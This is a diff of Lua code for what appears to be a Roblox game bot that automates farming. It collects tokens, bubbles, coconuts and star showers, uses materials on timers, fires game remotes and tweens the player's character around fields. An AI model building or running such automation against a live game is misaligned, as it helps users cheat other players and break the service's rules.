+		return false
+	end
+	return true
+end
 
+function Actions.tokenRank(tok)
+	local kind = Actions.tokenKind(tok)
+	if not kind then
+		return nil
+	end
+	local list = (type(Config.tokenPriorities) == "table" and #Config.tokenPriorities > 0) and Config.tokenPriorities or TokenPriorityDefault
+	for i, name in ipairs(list) do
+		if name == kind then
+			return i
+		end
+	end
+	for i, name in ipairs(AbilityTokenOrder) do
+		if name == kind then
+			return #list + i
+		end
+	end
+	return #list + #AbilityTokenOrder + 1
+end
 
+function Actions.tokenPriorityScore(tok, rootPosition, distanceWeight)
+	if not tok or not tok.Parent or not tok:IsA("BasePart") then
+		return math.huge
+	end
+	local kind = Actions.tokenKind(tok)
+	local rank = Actions.tokenRank(tok)
+	local distance = rootPosition and (Vector3.new(tok.Position.X - rootPosition.X, 0, tok.Position.Z - rootPosition.Z)).Magnitude or 0
+	local priority = rank and math.max(0, rank - 1) or (#AbilityTokenOrder + 8)
+	if kind == "Token Link" then
+		priority = -8
+	end
+	local weight = tonumber(distanceWeight) or 1
+	return distance * weight + priority * 7
+end
 
+function Actions.findBestToken(options)
+	options = options or {}
+	local cols = workspace:FindFirstChild("Collectibles")
+	local _, _, root = Game.character()
+	if not cols or not root then
+		return nil
+	end
+	local origin = options.origin or root.Position
+	local radius = tonumber(options.radius) or math.huge
+	local maxHeight = tonumber(options.maxHeight) or 250
+	local minHeight = tonumber(options.minHeight) or -250
+	local best, bestScore = nil, math.huge
+	for _, tok in ipairs(cols:GetChildren()) do
+		if tokenUsable(tok, options.maxTransparency or tokenMaxTrans()) and Actions.tokenAllowed(tok) then
+			local deltaY = tok.Position.Y - origin.Y
+			local delta = Vector3.new(tok.Position.X - origin.X, 0, tok.Position.Z - origin.Z).Magnitude
+			if delta <= radius and deltaY <= maxHeight and deltaY >= minHeight then
+				if not options.fieldPart or Game.inField(tok.Position, options.fieldPart) then
+					local score = Actions.tokenPriorityScore(tok, root.Position, options.distanceWeight)
+					if options.rareOnly then
+						local icon = Actions.tokenIcon(tok)
+						if not Actions.tweenLoot(Config, icon) then score = math.huge end
+					end
+					if score < bestScore then
+						best, bestScore = tok, score
+					end
+				end
+			end
+		end
+	end
+	return best, bestScore
+end
 
+local function isTokenLink(tok)
+	for _, ch in ipairs(tok:GetChildren()) do
+		if ch:IsA("Decal") or ch:IsA("Texture") then
+			if string.find(tostring(ch.Texture), "1629547638", 1, true) then
+				return true
+			end
+		end
+	end
+	return false
+end
 
 function Actions.restoreWalkMass()
 	if not Runtime.walkMassChanges then
@@ -1454,28 +2134,581 @@ local MaskOptions = {
 	"Propeller Hat", "None",
 }
 
+function Actions.getEquippedMask()
+	local char = Game.character()
+	if not char then
+		return nil
+	end
+	for _, child in ipairs(char:GetChildren()) do
+		if child:IsA("Accessory") then
+			for _, m in ipairs(MaskOptions) do
+				if m ~= "None" and child.Name:lower():find(m:lower():gsub("s$", ""), 1, true) then
+					return m
+				end
+			end
+		end
+	end
+	return nil
+end
 
+function Actions.particlePart(obj)
+	if not obj then
+		return nil
+	end
+	if obj:IsA("BasePart") then
+		return obj
+	end
+	if obj:IsA("Model") then
+		return obj.PrimaryPart or obj:FindFirstChildWhichIsA("BasePart", true)
+	end
+	return nil
+end
 
+function Actions.classifyParticleTarget(obj)
+	if not obj then
+		return nil, 99
+	end
+	local nl = obj.Name:lower()
+	local part = Actions.particlePart(obj)
+	if not part then
+		return nil, 99
+	end
+	if nl:find("bubble", 1, true) then
+		if nl:find("gold", 1, true) or nl:find("golden", 1, true) or obj:GetAttribute("Gold") == true or obj:FindFirstChild("Gold") then
+			return "gold_bubble", 1
+		end
+		local ok, h, s, v = pcall(function()
+			return part.Color:ToHSV()
+		end)
+		if ok and h >= 0.08 and h <= 0.17 and s >= 0.45 and v >= 0.55 then
+			return "gold_bubble", 1
+		end
+		return "bubble", 3
+	end
+	if nl:find("fuzz", 1, true) then
+		return "fuzz_bomb", 2
+	end
+	return nil, 99
+end
 
+function Actions.findParticleTarget(fieldPart)
+	if not Config.farmBubbles and not Config.farmFuzzBombs then
+		return nil, nil, nil
+	end
+	local particles = workspace:FindFirstChild("Particles")
+	local _, _, root = Game.character()
+	if not particles or not root or not fieldPart then
+		return nil, nil, nil
+	end
+	local frame = fieldPart.CFrame
+	local halfX, halfZ = fieldPart.Size.X * 0.5 + 4, fieldPart.Size.Z * 0.5 + 4
+	local bestObj, bestPart, bestKind = nil, nil, nil
+	local bestPrio, bestDist = 99, math.huge
+	local candidates = {}
+	for _, child in ipairs(particles:GetChildren()) do
+		candidates[#candidates + 1] = child
+		if child:IsA("Folder") then
+			for _, inner in ipairs(child:GetChildren()) do
+				candidates[#candidates + 1] = inner
+			end
+		end
+	end
+	for _, obj in ipairs(candidates) do
+		local kind, prio = Actions.classifyParticleTarget(obj)
+		if kind then
+			local allowed = (kind == "fuzz_bomb" and Config.farmFuzzBombs) or ((kind == "gold_bubble" or kind == "bubble") and Config.farmBubbles)
+			if allowed then
+				local p = Actions.particlePart(obj)
+				if p and p.Parent then
+					local lp = frame:PointToObjectSpace(p.Position)
+					if math.abs(lp.X) <= halfX and math.abs(lp.Z) <= halfZ and math.abs(lp.Y) <= 22 then
+						local d = Vector3.new(p.Position.X - root.Position.X, 0, p.Position.Z - root.Position.Z).Magnitude
+						if prio < bestPrio or (prio == bestPrio and d < bestDist) then
+							bestPrio = prio
+							bestDist = d
+							bestObj = obj
+							bestPart = p
+							bestKind = kind
+						end
+					end
+				end
+			end
+		end
+	end
+	if not bestObj and os.clock() - (Runtime.particleReportAt or 0) > 60 then
+		Runtime.particleReportAt = os.clock()
+		local seen, names = {}, {}
+		for _, obj in ipairs(candidates) do
+			if not seen[obj.Name] and #names < 30 then
+				seen[obj.Name] = true
+				names[#names + 1] = obj.Name
+			end
+		end
+		Logger.info("[Particles] no bubble/fuzz target; names here: " .. table.concat(names, ", "))
+	end
+	return bestObj, bestPart, bestKind
+end
 
+function Actions.facePosition(pos)
+	local _, _, root = Game.character()
+	if not root or not pos then
+		return
+	end
+	local flat = Vector3.new(pos.X, root.Position.Y, pos.Z)
+	if (flat - root.Position).Magnitude > 0.25 then
+		pcall(function()
+			root.CFrame = CFrame.lookAt(root.Position, flat)
+		end)
+	end
+end
 
+function Actions.farmParticleTarget(fieldPart, gen)
+	local obj, part, kind = Actions.findParticleTarget(fieldPart)
+	local _, hum, root = Game.character()
+	if not obj or not part or not hum or not root then
+		return false
+	end
+	local targetPos = part.Position
+	local isBubble = (kind == "gold_bubble" or kind == "bubble")
+	if isBubble and Config.faceBubbles then
+		Actions.facePosition(targetPos)
+	end
+	local walkPos = Vector3.new(targetPos.X, root.Position.Y, targetPos.Z)
+	local dist = (walkPos - root.Position).Magnitude
+	Actions.dig()
+	if dist <= 24 then
+		hum:MoveTo(walkPos)
+		local dl = os.clock() + math.clamp(dist / 30, 0.08, 0.65)
+		while Mover.isValid(gen) and obj.Parent and part.Parent and os.clock() < dl do
+			local _, _, r = Game.character()
+			if not r then
+				break
+			end
+			if isBubble and Config.faceBubbles then
+				Actions.facePosition(part.Position)
+			end
+			local curDist = Vector3.new(part.Position.X - r.Position.X, 0, part.Position.Z - r.Position.Z).Magnitude
+			if curDist <= 3.2 then
+				break
+			end
+			hum:MoveTo(Vector3.new(part.Position.X, r.Position.Y, part.Position.Z))
+			Services.RunService.Heartbeat:Wait()
+		end
+	else
+		Mover.moveTo(Vector3.new(targetPos.X, targetPos.Y + 1.5, targetPos.Z), gen, false)
+		if isBubble and Config.faceBubbles then
+			Actions.facePosition(part.Position)
+		end
+	end
+	return true
+end
 
+local function inFieldBounds(fp, pos, pad, maxY)
+	if not fp or not pos then
+		return false
+	end
+	local lp = fp.CFrame:PointToObjectSpace(pos)
+	local p = pad or 4
+	local my = maxY or 24
+	return math.abs(lp.X) <= fp.Size.X * 0.5 + p and math.abs(lp.Z) <= fp.Size.Z * 0.5 + p and math.abs(lp.Y) <= my
+end
 
 local WALK_MAX_STUDS = 60
 
+local function walkOrMoveToPart(part, gen, speedHint, useTween)
+	local _, hum, root = Game.character()
+	if not part or not part.Parent or not hum or not root then
+		return false
+	end
+	Actions.dig()
+	local dist = (Vector3.new(part.Position.X, root.Position.Y, part.Position.Z) - root.Position).Magnitude
+	if dist > WALK_MAX_STUDS then
+		Mover.tweenTo(Vector3.new(part.Position.X, part.Position.Y + 1.5, part.Position.Z), gen)
+	else
+		local deadline = os.clock() + math.clamp(dist / (speedHint or 24) + 0.6, 0.8, 4)
+		while Mover.isValid(gen) and part.Parent and os.clock() < deadline do
+			local _, _, r = Game.character()
+			if not r then
+				break
+			end
+			local flat = Vector3.new(part.Position.X - r.Position.X, 0, part.Position.Z - r.Position.Z)
+			if flat.Magnitude <= 3.5 then
+				break
+			end
+			if Config.autoDodgeMobs and not Actions.safePosition(r.Position, nil, Actions.hazards()) then
+				return false
+			end
+			hum:MoveTo(Vector3.new(part.Position.X, r.Position.Y, part.Position.Z))
+			Services.RunService.Heartbeat:Wait()
+		end
+	end
+	if part.Parent then
+		local _, _, rootNow = Game.character()
+		if rootNow and (rootNow.Position - part.Position).Magnitude <= 8 then
+			Runtime.touchedTokens = Runtime.touchedTokens or {}
+			Runtime.touchedTokens[part] = os.clock()
+		end
+	end
+	Actions.dig()
+	return true
+end
 
+local function findNearestInContainers(fp, containers, matchFn, pad, maxY)
+	local _, _, root = Game.character()
+	if not fp or not root then
+		return nil
+	end
+	local bestPart, bestDist = nil, math.huge
+	for _, container in ipairs(containers) do
+		if container then
+			for _, obj in ipairs(container:GetChildren()) do
+				if matchFn(obj) then
+					local p = obj:IsA("BasePart") and obj or Actions.particlePart(obj)
+					if p and p.Parent and inFieldBounds(fp, p.Position, pad, maxY) then
+						local d = Vector3.new(p.Position.X - root.Position.X, 0, p.Position.Z - root.Position.Z).Magnitude
+						if d < bestDist then
+							bestDist = d
+							bestPart = p
+						end
+					end
+				end
+			end
+		end
+	end
+	return bestPart
+end
 
+function Actions.farmBloomsStep(fp, gen)
+	if not Config.farmBlooms then
+		return false
+	end
+	local containers = {
+		workspace:FindFirstChild("Particles"),
+		workspace:FindFirstChild("Blooms"),
+		workspace:FindFirstChild("Bloom"),
+	}
+	local p = findNearestInContainers(fp, containers, function(obj)
+		local nl = obj.Name:lower()
+		if nl:find("petal", 1, true) then
+			return false
+		end
+		return nl:find("bloom", 1, true) ~= nil
+			or nl:find("pollenbloom", 1, true) ~= nil
+	end, 6, 26)
+	if not p then
+		return false
+	end
+	return walkOrMoveToPart(p, gen, 28, false)
+end
 
+function Actions.collectPetalDropsStep(fp, gen)
+	if not Config.farmPetalDrops then
+		return false
+	end
+	local containers = {
+		workspace:FindFirstChild("Collectibles"),
+		workspace:FindFirstChild("Particles"),
+		workspace:FindFirstChild("Blooms"),
+	}
+	local p = findNearestInContainers(fp, containers, function(obj)
+		local nl = obj.Name:lower()
+		if nl:find("petal", 1, true) then
+			return true
+		end
+		if obj:IsA("BasePart") then
+			local d = obj:FindFirstChildOfClass("Decal") or obj:FindFirstChildOfClass("Texture")
+			if d and type(d.Texture) == "string" and d.Texture:lower():find("petal", 1, true) then
+				return true
+			end
+		end
+		return false
+	end, 8, 22)
+	if not p then
+		return false
+	end
+	local ok = walkOrMoveToPart(p, gen, 32, false)
+	if ok then
+		Stats.tokensCollected = Stats.tokensCollected + 1
+	end
+	return ok
+end
 
+function Actions.walkFlamesStep(fp, gen)
+	if not Config.walkFlames then
+		return false
+	end
+	local containers = {
+		workspace:FindFirstChild("PlayerFlames"),
+		workspace:FindFirstChild("Particles"),
+	}
+	local p = findNearestInContainers(fp, containers, function(obj)
+		local nl = obj.Name:lower()
+		return nl:find("flame", 1, true) ~= nil
+	end, 4, 16)
+	if not p then
+		return false
+	end
+	return walkOrMoveToPart(p, gen, 32, false)
+end
 
+function Actions.playPuppyBallStep(fp, gen)
+	if not Config.playPuppyBall then
+		return false
+	end
+	local containers = {
+		workspace:FindFirstChild("Particles"),
+		workspace,
+	}
+	local p = findNearestInContainers(fp, containers, function(obj)
+		local nl = obj.Name:lower()
+		return nl:find("puppyball", 1, true) ~= nil
+			or (nl == "ball" and (obj:IsA("BasePart") or obj:IsA("Model")))
+	end, 8, 20)
+	if not p then
+		return false
+	end
+	return walkOrMoveToPart(p, gen, 30, false)
+end
 
+function Actions.catchFallingCoconutsStep(fp, gen)
+	if not Config.collectCoconuts then
+		return false
+	end
+	local p = findNearestInContainers(fp, { workspace:FindFirstChild("Particles") }, function(obj)
+		local nl = obj.Name:lower()
+		if nl:find("coconut", 1, true) and not nl:find("combo", 1, true) then
+			return true
+		end
+		if nl == "warningdisk" then
+			local part = obj:IsA("BasePart") and obj or Actions.particlePart(obj)
+			if part then
+				local ok, h, s, v = pcall(function() return part.Color:ToHSV() end)
+				if ok and s < 0.25 and v > 0.65 then
+					return true
+				end
+			end
+		end
+		return false
+	end, 6, 18)
+	if not p then
+		return false
+	end
+	return walkOrMoveToPart(p, gen, math.max(30, Config.cocoTweenSpeed * 0.4), true)
+end
 
+function Actions.farmComboCoconutsStep(fp, gen)
+	if not Config.farmComboCoconuts then
+		return false
+	end
+	if Config.onlyExtendCocoBuff then
+		local ok, bt = pcall(function()
+			return require(Services.ReplicatedStorage:WaitForChild("BuffTile", 1))
+		end)
+		if ok and bt and bt.GetBuffInfo then
+			local ok2, info = pcall(bt.GetBuffInfo, "Coconut Combo")
+			if ok2 and type(info) == "table" and tonumber(info.TimeLeft) and tonumber(info.TimeLeft) > Config.extendBelow then
+				return false
+			end
+		end
+	end
+	local p = findNearestInContainers(fp, { workspace:FindFirstChild("Particles") }, function(obj)
+		local nl = obj.Name:lower()
+		return nl:find("combo", 1, true) ~= nil and nl:find("coco", 1, true) ~= nil
+	end, 8, 22)
+	if not p then
+		return false
+	end
+	return walkOrMoveToPart(p, gen, math.max(34, Config.comboCocoTweenSpeed * 0.45), true)
+end
 
+function Actions.collectStarShowersStep(fp, gen)
+	if not Config.collectShowers and not Config.farmMeteorShowers then
+		return false
+	end
+	local p = findNearestInContainers(fp, { workspace:FindFirstChild("Particles") }, function(obj)
+		local nl = obj.Name:lower()
+		if Config.collectShowers and (nl:find("starshower", 1, true) or nl:find("shootingstar", 1, true) or (nl:find("star", 1, true) and nl:find("target", 1, true))) then
+			return true
+		end
+		if Config.farmMeteorShowers and nl:find("meteor", 1, true) then
+			return true
+		end
+		return false
+	end, 10, 26)
+	if not p then
+		return false
+	end
+	return walkOrMoveToPart(p, gen, math.max(34, Config.starShowerTweenSpeed * 0.45), Config.tweenToShower)
+end
 
+function Actions.hitPreciseCrosshairsStep(fp, gen)
+	local want = Config.farmPreciseCrosshairs
+	if not want and Config.standCrosshair then
+		local pct = Game.bagRatio() * 100
+		want = pct >= (Config.standCrosshairAt or 90)
+	end
+	if not want then
+		return false
+	end
+	local p = findNearestInContainers(fp, { workspace:FindFirstChild("Particles") }, function(obj)
+		local nl = obj.Name:lower()
+		return nl:find("crosshair", 1, true) ~= nil or nl:find("precisetarget", 1, true) ~= nil
+	end, 6, 20)
+	if not p then
+		return false
+	end
+	return walkOrMoveToPart(p, gen, 34, false)
+end
 
+function Actions.collectTokenLinkStep(fp, gen)
+	if type(Config.abilityTokens) == "table" and Config.abilityTokens["Token Link"] == false then
+		return false
+	end
+	local cols = workspace:FindFirstChild("Collectibles")
+	if not cols then
+		return false
+	end
+	local maxTrans = tokenMaxTrans()
+	local p = findNearestInContainers(fp, { cols }, function(obj)
+		if not tokenUsable(obj, maxTrans) then
+			return false
+		end
+		if Runtime.touchedTokens and Runtime.touchedTokens[obj] then
+			return false
+		end
+		return isTokenLink(obj)
+	end, 2, 14)
+	if not p then
+		return false
+	end
+	if not Runtime.touchedTokens then
+		Runtime.touchedTokens = {}
+	end
+	local ok = walkOrMoveToPart(p, gen, 34, false)
+	if ok and not p.Parent then
+		Runtime.touchedTokens[p] = os.clock()
+		Stats.tokensCollected = Stats.tokensCollected + 1
+		Runtime.goldStreak = 0
+	end
+	return ok
+end
 
+function Actions.collectSmileyTokensStep(fp, gen)
+	if not Config.farmDigitalSmiley then
+		return false
+	end
+	if type(Config.abilityTokens) == "table" and Config.abilityTokens["Smile Token"] == false then
+		return false
+	end
+	local cols = workspace:FindFirstChild("Collectibles")
+	if not cols then
+		return false
+	end
+	local maxTrans = tokenMaxTrans()
+	local p = findNearestInContainers(fp, { cols }, function(obj)
+		if not tokenUsable(obj, maxTrans) then
+			return false
+		end
+		local nl = obj.Name:lower()
+		if not Actions.tokenAllowed(obj) then
+			return false
+		end
+		if nl:find("smile", 1, true) then
+			return true
+		end
+		local d = obj:FindFirstChildOfClass("Decal") or obj:FindFirstChildOfClass("Texture")
+		if d and type(d.Texture) == "string" and d.Texture:lower():find("smile", 1, true) then
+			return true
+		end
+		return false
+	end, 3, 14)
+	if not p then
+		return false
+	end
+	local ok = walkOrMoveToPart(p, gen, 32, false)
+	if ok and not p.Parent then
+		Stats.tokensCollected = Stats.tokensCollected + 1
+	end
+	return ok
+end
 
+function Actions.collectMarkTokensStep(fp, gen)
+	local ds = Config.digitalSmiley
+	if not Config.farmDigitalSmiley or not ds or not ds.marksOnField then
+		return false
+	end
+	local cols = workspace:FindFirstChild("Collectibles")
+	if not cols then
+		return false
+	end
+	local maxTrans = tokenMaxTrans()
+	local p = findNearestInContainers(fp, { cols }, function(obj)
+		if not tokenUsable(obj, maxTrans) then
+			return false
+		end
+		local nl = obj.Name:lower()
+		if nl:find("mark", 1, true) then
+			if not Actions.tokenAllowed(obj) then
+				return false
+			end
+			local kind = Actions.tokenKind(obj)
+			if kind and (kind == "Honey Mark" or kind == "Pollen Mark" or kind == "Festive Mark") then
+				return false
+			end
+			if type(Config.abilityTokens) == "table" then
+				for _, markName in ipairs({ "Honey Mark", "Pollen Mark", "Festive Mark" }) do
+					if Config.abilityTokens[markName] ~= false then
+						return true
+					end
+				end
+				return false
+			end
+			return true
+		end
+		local d = obj:FindFirstChildOfClass("Decal") or obj:FindFirstChildOfClass("Texture")
+		return d ~= nil and type(d.Texture) == "string" and d.Texture:lower():find("mark", 1, true) ~= nil
+	end, 3, 18)
+	if not p then
+		return false
+	end
+	local ok = walkOrMoveToPart(p, gen, 32, false)
+	if ok then
+		Stats.tokensCollected = Stats.tokensCollected + 1
+	end
+	return ok
+end
 
+function Actions.collectDupedTokensStep(fp, gen)
+	if not Config.farmDigitalDuped then
+		return false
+	end
+	local cols = workspace:FindFirstChild("Collectibles")
+	if not cols then
+		return false
+	end
+	local maxTrans = tokenMaxTrans()
+	local p = findNearestInContainers(fp, { cols }, function(obj)
+		if not tokenUsable(obj, maxTrans) then
+			return false
+		end
+		local nl = obj.Name:lower()
+		if nl:find("duped", 1, true) or nl:find("dup", 1, true) then
+			return Actions.tokenAllowed(obj)
+		end
+		if obj:GetAttribute("Duped") == true or obj:FindFirstChild("Duped") then
+			return true
+		end
+		return false
+	end, 3, 14)
+	if not p then
+		return false
+	end
+	local ok = walkOrMoveToPart(p, gen, 32, false)
+	if ok then
+		Stats.tokensCollected = Stats.tokensCollected + 1
+	end
+	return ok
+end
 
 local MaterialOrder = {
 	"Red Extract", "Blue Extract", "Enzymes", "Oil", "Glue", "Tropical Drink",
@@ -1495,22 +2728,651 @@ function Actions.getBuffStart(buffName)
 	return nil
 end
 
+function Actions.isBuffActive(buffName, particleHints)
+	local info = Actions.getBuffStart(buffName)
+	if type(info) == "number" and info > 0 then
+		return true
+	elseif type(info) == "table" then
+		if tonumber(info.TimeLeft) and tonumber(info.TimeLeft) > 0 then
+			return true
+		end
+		if info.Active == true then
+			return true
+		end
+	elseif info == true then
+		return true
+	end
+	if particleHints then
+		local parts = workspace:FindFirstChild("Particles")
+		if parts then
+			for _, obj in ipairs(parts:GetChildren()) do
+				local nl = obj.Name:lower()
+				for _, hint in ipairs(particleHints) do
+					if nl:find(hint, 1, true) then
+						return true
+					end
+				end
+			end
+		end
+	end
+	return false
+end
 
+function Actions.hasPassive(passiveName)
+	if not passiveName then
+		return false
+	end
+	local want = passiveName:lower()
+	local cache = Runtime.passiveCache or {}
+	Runtime.passiveCache = cache
+	local now = os.clock()
+	if cache[want] and now - cache[want].ts < 10 then
+		return cache[want].val
+	end
+	local found = false
+	local ok, csc = pcall(function()
+		return require(Services.ReplicatedStorage.ClientStatCache)
+	end)
+	if ok and csc and csc.Get then
+		local ok2, stats = pcall(function() return csc:Get() end)
+		if ok2 and type(stats) == "table" then
+			local amulets = stats.EquippedAmulets or stats.Amulets
+			if type(amulets) == "table" then
+				for _, am in pairs(amulets) do
+					if type(am) == "table" then
+						local pList = am.Passives or am.Passive
+						if type(pList) == "string" and pList:lower():find(want, 1, true) then
+							found = true
+						elseif type(pList) == "table" then
+							for _, pn in pairs(pList) do
+								if type(pn) == "string" and pn:lower():find(want, 1, true) then
+									found = true
+								end
+							end
+						end
+					end
+				end
+			end
+			if not found and type(stats.Passives) == "table" then
+				for _, pn in pairs(stats.Passives) do
+					if type(pn) == "string" and pn:lower():find(want, 1, true) then
+						found = true
+					end
+				end
+			end
+		end
+	end
 
+	cache[want] = { val = found, ts = now }
+	return found
+end
 
+function Actions.isPopStarActive()
+	return Actions.isBuffActive("Pop Star", { "popstar", "pop star" })
+end
 
+function Actions.isScorchStarActive()
+	return Actions.isBuffActive("Scorch Star", { "scorchstar", "scorch star" })
+end
 
+function Actions.isStarSawActive()
+	return Actions.isBuffActive("Star Saw", { "starsaw", "star saw" })
+end
 
+function Actions.tickMaterials()
+	if not Config.useMaterials or type(Config.materials) ~= "table" then
+		return
+	end
+	Runtime.matLastUsed = Runtime.matLastUsed or {}
+	local now = os.time()
+	for _, name in ipairs(MaterialOrder) do
+		local mc = Config.materials[name]
+		if mc and mc.enabled then
+			local last = Runtime.matLastUsed[name] or 0
+			local lo = tonumber(mc.minCd) or 1
+			local hi = tonumber(mc.maxCd) or (lo * 2)
+			local mins = math.clamp(tonumber(mc.interval) or lo, lo, hi)
+			local minGap = math.max(5, mins * 60)
+			local shouldUse = false
+			if mc.mode == "On Buff End" then
+				if not Actions.isBuffActive(mc.buff or name, nil) and (now - last >= 6) then
+					shouldUse = true
+				end
+			else
+				if now - last >= minGap then
+					shouldUse = true
+				end
+			end
+			if shouldUse then
+				Runtime.matLastUsed[name] = now
+				pcall(function()
+					Game.fireRemote("PlayerActivesCommand", { Name = name })
+				end)
+			end
+		end
+	end
+end
 
+function Actions.tickStarSaw(gen)
+	if not Config.autoStarSaw then
+		return
+	end
+	if not Actions.hasPassive("Star Saw") then
+		return
+	end
+	local active = Actions.isStarSawActive()
+	if active then
+		Runtime.starSawWasActive = true
+		return
+	end
+	if Runtime.starSawWasActive then
+		Runtime.starSawWasActive = false
+		Runtime.starSawEndedAt = os.clock()
+		return
+	end
+	local endedAt = Runtime.starSawEndedAt or 0
+	if os.clock() - endedAt < 32 then
+		return
+	end
+	local lastFire = Runtime.starSawLastFire or 0
+	if os.clock() - lastFire < 10 then
+		return
+	end
+	Runtime.starSawLastFire = os.clock()
+	for _ = 1, 3 do
+		if gen and not Mover.isValid(gen) then
+			break
+		end
+		pcall(function()
+			Game.fireRemote("PlayerActivesCommand", { Name = "Stinger" })
+		end)
+		task.wait(0.25)
+	end
+end
 
+function Actions.popStarBubbleRouteStep(fp, gen)
+	if not Config.farmPopStar or not Actions.hasPassive("Pop Star") or not Actions.isPopStarActive() then
+		return false
+	end
+	local particles = workspace:FindFirstChild("Particles")
+	local _, hum, root = Game.character()
+	if not particles or not hum or not root or not fp then
+		return false
+	end
+	local bubbles = {}
+	for _, obj in ipairs(particles:GetChildren()) do
+		local kind = Actions.classifyParticleTarget(obj)
+		if kind == "gold_bubble" or kind == "bubble" then
+			local p = Actions.particlePart(obj)
+			if p and p.Parent and inFieldBounds(fp, p.Position, 6, 24) then
+				table.insert(bubbles, { obj = obj, part = p, gold = (kind == "gold_bubble") })
+			end
+		end
+	end
+	if #bubbles == 0 then
+		return false
+	end
+	local curPos = root.Position
+	local popped = 0
+	while #bubbles > 0 and popped < 6 and Mover.isValid(gen) do
+		local bestIdx, bestScore = 1, math.huge
+		for i, b in ipairs(bubbles) do
+			if b.part and b.part.Parent then
+				local d = Vector3.new(b.part.Position.X - curPos.X, 0, b.part.Position.Z - curPos.Z).Magnitude
+				local neighbors = 0
+				for j, o in ipairs(bubbles) do
+					if i ~= j and o.part and o.part.Parent then
+						local nd = Vector3.new(o.part.Position.X - b.part.Position.X, 0, o.part.Position.Z - b.part.Position.Z).Magnitude
+						if nd <= 12 then
+							neighbors = neighbors + 1
+						end
+					end
+				end
+				local score = d - (b.gold and 10 or 0) - math.min(neighbors, 5) * 3.2
+				if score < bestScore then
+					bestScore = score
+					bestIdx = i
+				end
+			end
+		end
+		local pick = table.remove(bubbles, bestIdx)
+		if not pick or not pick.part or not pick.part.Parent then
+			break
+		end
+		local targetPos = pick.part.Position
+		local _, h, r = Game.character()
+		if not h or not r then
+			break
+		end
+		if Config.faceBubbles then
+			Actions.facePosition(targetPos)
+		end
+		local dist = Vector3.new(targetPos.X - r.Position.X, 0, targetPos.Z - r.Position.Z).Magnitude
+		Actions.dig()
+		h:MoveTo(Vector3.new(targetPos.X, r.Position.Y, targetPos.Z))
+		local dl = os.clock() + math.clamp(dist / 36, 0.08, 0.55)
+		while Mover.isValid(gen) and pick.part.Parent and os.clock() < dl do
+			local _, _, rr = Game.character()
+			if not rr then
+				break
+			end
+			if Vector3.new(pick.part.Position.X - rr.Position.X, 0, pick.part.Position.Z - rr.Position.Z).Magnitude <= 3.3 then
+				break
+			end
+			h:MoveTo(Vector3.new(pick.part.Position.X, rr.Position.Y, pick.part.Position.Z))
+			Services.RunService.Heartbeat:Wait()
+		end
+		curPos = targetPos
+		popped = popped + 1
+		if not Actions.isPopStarActive() then
+			break
+		end
+	end
+	return popped > 0
+end
 
+function Actions.scorchStarStep(fp, gen)
+	if not Config.farmScorchStar or not Actions.hasPassive("Scorch Star") then
+		return false
+	end
+	local _, hum, root = Game.character()
+	if not hum or not root or not fp then
+		return false
+	end
+	local scorchOn = Actions.isScorchStarActive()
+	local containers = {
+		workspace:FindFirstChild("PlayerFlames"),
+		workspace:FindFirstChild("Particles"),
+	}
+	if scorchOn then
+		Runtime.scorchRedTokens = 0
+		local bestDark, bestDarkD = nil, math.huge
+		local bestAny, bestAnyD = nil, math.huge
+		for _, c in ipairs(containers) do
+			if c then
+				for _, obj in ipairs(c:GetChildren()) do
+					local nl = obj.Name:lower()
+					if nl:find("flame", 1, true) then
+						local p = obj:IsA("BasePart") and obj or Actions.particlePart(obj)
+						if p and p.Parent and inFieldBounds(fp, p.Position, 6, 18) then
+							local d = Vector3.new(p.Position.X - root.Position.X, 0, p.Position.Z - root.Position.Z).Magnitude
+							local isDark = nl:find("dark", 1, true) ~= nil
+							if not isDark then
+								local ok, _, _, v = pcall(function() return p.Color:ToHSV() end)
+								if ok and v < 0.45 then
+									isDark = true
+								end
+							end
+							if isDark and d < bestDarkD then
+								bestDark = p
+								bestDarkD = d
+							end
+							if d < bestAnyD then
+								bestAny = p
+								bestAnyD = d
+							end
+						end
+					end
+				end
+			end
+		end
+		local target = bestDark or bestAny
+		if target then
+			local cols = workspace:FindFirstChild("Collectibles")
+			if cols then
+				local bestTok, bestTokD = nil, 14
+				local maxTrans = tokenMaxTrans()
+				for _, tok in ipairs(cols:GetChildren()) do
+					if tokenUsable(tok, maxTrans) then
+						if not (Config.ignoreTrashTokens and Actions.isTrashToken(tok)) then
+							local td = Vector3.new(tok.Position.X - target.Position.X, 0, tok.Position.Z - target.Position.Z).Magnitude
+							if td < bestTokD then
+								bestTok = tok
+								bestTokD = td
+							end
+						end
+					end
+				end
+				if bestTok then
+					walkOrMoveToPart(bestTok, gen, 34, false)
+					Stats.tokensCollected = Stats.tokensCollected + 1
+				end
+			end
+			walkOrMoveToPart(target, gen, 34, false)
+			return true
+		end
+		return false
+	end
+	local minT = math.clamp(tonumber(Config.scorchMinTokens) or 24, 15, 28)
+	if (Runtime.scorchRedTokens or 0) >= minT then
+		local xf = findNearestInContainers(fp, containers, function(obj)
+			local nl = obj.Name:lower()
+			return nl:find("xflame", 1, true) ~= nil or nl:find("x-flame", 1, true) ~= nil or nl:find("flame", 1, true) ~= nil
+		end, 6, 18)
+		if xf then
+			walkOrMoveToPart(xf, gen, 34, false)
+			return true
+		end
+	end
+	return false
+end
 
+local function findBestBalloonSpot(fp)
+	local bFolder = workspace:FindFirstChild("Balloons")
+	local fb = bFolder and (bFolder:FindFirstChild("FieldBalloons") or bFolder)
+	if not fb or not fp then
+		return nil
+	end
+	local pts = {}
+	for _, obj in ipairs(fb:GetChildren()) do
+		local p = obj:IsA("BasePart") and obj or Actions.particlePart(obj)
+		if p and p.Parent and inFieldBounds(fp, p.Position, 10, 80) then
+			table.insert(pts, p.Position)
+		end
+	end
+	if #pts == 0 then
+		return nil
+	end
+	local bestPos, bestScore = nil, -1
+	for _, pos in ipairs(pts) do
+		local count = 0
+		for _, o in ipairs(pts) do
+			local d = Vector3.new(o.X - pos.X, 0, o.Z - pos.Z).Magnitude
+			if d <= 18 then
+				count = count + 1
+			end
+		end
+		if count > bestScore then
+			bestScore = count
+			bestPos = pos
+		end
+	end
+	return bestPos
+end
 
+local function isCloudBuffMax()
+	local info = Actions.getBuffStart("Cloud")
+	if not info then
+		info = Actions.getBuffStart("Cloud Boost")
+	end
+	if type(info) == "table" then
+		local stacks = tonumber(info.Stacks or info.Count or info.Level) or 0
+		local maxS = tonumber(info.MaxStacks or info.Max) or 1
+		if maxS > 0 and stacks >= maxS then
+			return true
+		end
+		if tonumber(info.TimeLeft) and tonumber(info.TimeLeft) > 0 then
+			return true
+		end
+		return info.Active == true
+	elseif type(info) == "number" then
+		return info > 0
